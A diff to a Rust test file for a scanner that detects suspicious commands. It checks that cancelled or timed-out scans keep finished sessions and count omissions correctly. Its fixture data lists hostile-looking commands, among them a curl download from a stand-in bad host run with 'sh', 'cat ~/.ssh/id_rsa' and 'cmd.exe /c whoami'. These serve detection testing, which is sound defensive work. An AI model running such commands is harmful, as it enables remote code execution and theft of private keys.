@@ -1,7 +1,7 @@
 //! Scan control can end the work at every one of its checks.
 use super::*;
 use crate::v2::{EvaluationCompletion, ScanControl, compile_rule_v1};
-use std::collections::BTreeSet;
+use std::collections::{BTreeMap, BTreeSet};
 use std::panic::{AssertUnwindSafe, catch_unwind};
 
 /// What a caller sees of each session, but the replay identities, which a
@@ -66,6 +66,7 @@ fn sweep(
     assert_eq!(full.interruption(), None);
     let all = sessions(&full);
     let mut kept = BTreeSet::new();
+    let mut left_out = BTreeMap::new();
     let mut faults = Vec::new();
     let mut last = 0;
     for at in 1.. {
@@ -74,14 +75,15 @@ fn sweep(
             faults.push(format!("{at}: panic"));
             continue;
         };
-        let evaluation = match result {
-            Ok(streamed) => streamed.evaluation,
+        let streamed = match result {
+            Ok(streamed) => streamed,
             Err(error) => {
                 faults.push(format!("{at}: {error:?}, {last} sessions before"));
                 continue;
             }
         };
-        let found = sessions(&evaluation);
+        let evaluation = &streamed.evaluation;
+        let found = sessions(evaluation);
         if evaluation.interruption().is_none() {
             assert_eq!(found, all);
             break;
@@ -91,6 +93,18 @@ fn sweep(
             .sessions()
             .iter()
             .flat_map(|s| s.action_findings());
+        // What is left out is told of the finished sessions only, whatever the
+        // work on the next one came to.
+        let ids = evaluation.sessions().iter().map(|s| s.session_id());
+        let ids = ids.map(|id| id.map(CorrelationId::value));
+        let ids = ids.collect::<BTreeSet<_>>();
+        let mut places = streamed.unevaluated.iter();
+        let told = (
+            evaluation.omissions(),
+            streamed.unevaluated_observations,
+            streamed.unlisted_records,
+        );
+        let before = left_out.entry(found.len()).or_insert(told);
         let mut wrong = Vec::new();
         for (holds, what) in [
             (evaluation.interruption() == Some(stop), "stop"),
@@ -106,6 +120,15 @@ fn sweep(
             (
                 actions.clone().all(|a| a.replay_identity().is_none()),
                 "replay identity",
+            ),
+            (
+                places.all(|place| ids.contains(&place.session_id.as_deref())),
+                "unit of an unfinished session",
+            ),
+            (*before == told, "count changed"),
+            (
+                !found.is_empty() || told == Default::default(),
+                "count without a session",
             ),
         ] {
             if !holds {
@@ -124,7 +147,7 @@ fn sweep(
 
 /// The bundled rules and chains that the source below matches. Each rule of a scan
 /// makes checks of its own for every observation.
-fn few_rules() -> String {
+fn few_rule_set() -> telltale_rules::CompiledRuleSet {
     let names = [
         "execution.shell",
         "network.download",
@@ -144,7 +167,8 @@ fn few_rules() -> String {
     };
     let documents = documents.filter(named).collect::<Vec<_>>();
     assert_eq!(documents.len(), names.len());
-    documents.join("\n---\n")
+    let documents = documents.join("\n---\n");
+    telltale_rules::load_rule_set_from_documents(&[&documents], None).unwrap()
 }
 
 /// The same of the process-chain rules.
@@ -201,12 +225,12 @@ fn small_source() -> Vec<CanonicalObservationV2> {
     };
     [
         ("a", "1", "curl -o x.sh https://bad.example.invalid/x.sh"),
-        ("b", "2", "cmd.exe /c whoami"),
+        ("b", "2", "git status"),
         ("a", "3", "sh x.sh"),
         ("", "4", "git status"),
         ("a", "3", "sh x.sh"),
         ("", "5", "cat ~/.ssh/id_rsa"),
-        ("b", "6", "cmd.exe /c hostname"),
+        ("b", "6", "cmd.exe /c whoami"),
     ]
     .into_iter()
     .enumerate()
@@ -214,39 +238,88 @@ fn small_source() -> Vec<CanonicalObservationV2> {
     .collect()
 }
 
+/// How a source is read, and what stops it.
+type Case<'s> = (&'s Setup, (HeldLimits, usize), ScanStop);
+
+/// Stops the small source at every check in each case. Gives how many records were
+/// shortened and how many observations not evaluated without a stop.
+fn sweep_all(cases: &[Case<'_>]) -> Vec<(usize, usize)> {
+    let rules = compile_rule_v1(&few_rule_set().compatibility_export()).unwrap();
+    let (chains, observations) = (few_process_rules(), small_source());
+    let (rules, chains, observations) = (&rules, &chains, &observations);
+    std::thread::scope(|scope| {
+        let sweeps = cases.iter().map(|(setup, how, stop)| {
+            scope.spawn(move || {
+                let setup = (*setup, rules, chains);
+                let (kept, sessions) = sweep(setup, observations, *how, *stop);
+                assert!(sessions >= 3, "{sessions}");
+                assert_eq!(kept, (0..sessions).collect());
+                let (full, _) = stopped(setup, observations, *how, u32::MAX, *stop);
+                let full = full.unwrap();
+                let shortened = full.evaluation.omissions().shortened_action_records;
+                (shortened, full.unevaluated_observations)
+            })
+        });
+        let sweeps = sweeps.collect::<Vec<_>>().into_iter();
+        sweeps.map(|sweep| sweep.join().unwrap()).collect()
+    })
+}
+
 #[test]
 fn a_stop_at_any_check_keeps_the_finished_sessions() {
-    let observations = small_source();
     let few = HeldLimits {
         recent: 1,
         ..HeldLimits::default()
     };
     let (detailed, plain) = (Setup::new(true), Setup::new(false));
     let mut tokenized = Setup::new(true);
-    let rules = telltale_rules::load_rule_set_from_documents(&[&few_rules()], None).unwrap();
-    let rules = compile_rule_v1(&rules.compatibility_export()).unwrap();
-    let chains = few_process_rules();
     let config = TokenizationConfig::new(TokenizationSpec::default()).unwrap();
+    let rules = compile_rule_v1(&few_rule_set().compatibility_export()).unwrap();
     tokenized.tokenization = Some(CompiledTokenization::compile(&rules, config, &[]).unwrap());
-    let all = Setup::new(true).whole(&observations);
+    let all = detailed.whole(&small_source());
     let linked = |action: &ActionFinding| action.supporting_observation_ids().len() > 1;
     assert!(all.actions.iter().any(linked));
     let whole = HeldLimits::default();
     use ScanStop::{Cancelled, DeadlineExceeded};
-    let (rules, chains, observations) = (&rules, &chains, &observations);
-    std::thread::scope(|scope| {
-        for (setup, how, stop) in [
-            (&detailed, (whole, 7), Cancelled),
-            (&detailed, (few, 3), Cancelled),
-            (&detailed, (few, 3), DeadlineExceeded),
-            (&plain, (few, 3), DeadlineExceeded),
-            (&tokenized, (few, 3), Cancelled),
-        ] {
-            scope.spawn(move || {
-                let (kept, sessions) = sweep((setup, rules, chains), observations, how, stop);
-                assert!(sessions >= 3, "{sessions}");
-                assert_eq!(kept, (0..sessions).collect());
-            });
-        }
-    });
+    sweep_all(&[
+        (&detailed, (whole, 7), Cancelled),
+        (&detailed, (few, 3), Cancelled),
+        (&detailed, (few, 3), DeadlineExceeded),
+        (&plain, (few, 3), DeadlineExceeded),
+        (&tokenized, (few, 3), Cancelled),
+    ]);
+}
+
+/// The records of a session that a stop interrupted are not reported, so those that
+/// lacked their context are not counted.
+#[test]
+fn a_stop_counts_no_shortened_record_of_an_unfinished_session() {
+    let no_text = HeldLimits {
+        text: 0,
+        ..HeldLimits::default()
+    };
+    let setup = Setup::new(true);
+    let left_out = sweep_all(&[(&setup, (no_text, 7), ScanStop::DeadlineExceeded)]);
+    assert!(left_out[0].0 > 0);
+}
+
+/// Nor are the observations of such a session listed that were not evaluated.
+#[test]
+fn a_stop_lists_no_unit_of_an_unfinished_session() {
+    let no_chains = HeldLimits {
+        chains: 0,
+        ..HeldLimits::default()
+    };
+    // The last two are not read at all.
+    let no_room = HeldLimits {
+        observations: 5,
+        ..HeldLimits::default()
+    };
+    let setup = Setup::new(true);
+    let left_out = sweep_all(&[
+        (&setup, (no_chains, 7), ScanStop::DeadlineExceeded),
+        (&setup, (no_room, 7), ScanStop::DeadlineExceeded),
+    ]);
+    assert!(left_out[0].1 > 0);
+    assert_eq!(left_out[1].1, 2);
 }
